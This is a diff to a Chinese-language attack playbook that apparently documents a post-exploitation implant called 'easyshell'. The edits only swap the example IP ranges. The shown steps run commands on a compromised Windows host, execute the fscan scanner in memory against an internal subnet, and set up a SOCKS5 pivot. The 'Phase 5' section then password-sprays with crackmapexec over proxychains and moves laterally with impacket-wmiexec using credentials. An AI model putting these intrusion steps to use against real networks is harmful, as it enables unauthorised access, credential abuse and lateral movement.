@@ -91,16 +91,16 @@ PASSWORD_PATTERNS = [
 
 ```python
 easyshell_exec_cmd(uid, "ipconfig")
-# 假设网段 192.168.80.0/24
+# 假设网段 10.0.0.0/24
 
 easyshell_memory_exec(
     uid,
     "easyshell_plugins/tools/fscan.exe",
     "inline-bin",
-    "-h 192.168.80.0/24 -np -o C:/scan_80.txt",
+    "-h 10.0.0.0/24 -np -o C:/scan.txt",
 )
 # sleep 12s
-easyshell_read_file(uid, "C:/scan_80.txt")
+easyshell_read_file(uid, "C:/scan.txt")
 ```
 
 ### 方案 B：SOCKS5 + 本机扫
@@ -116,8 +116,8 @@ easyshell_stop_socks5(uid, 1080)
 ## 五、Phase 5: 密码喷洒 + 横向
 
 ```bash
-proxychains crackmapexec smb 192.168.80.0/24 -u users.txt -p pass.txt
-proxychains impacket-wmiexec 'admin:pass@192.168.80.148'
+proxychains crackmapexec smb 10.0.0.0/24 -u users.txt -p pass.txt
+proxychains impacket-wmiexec 'admin:admin@10.0.0.148'
 ```
 
 ---
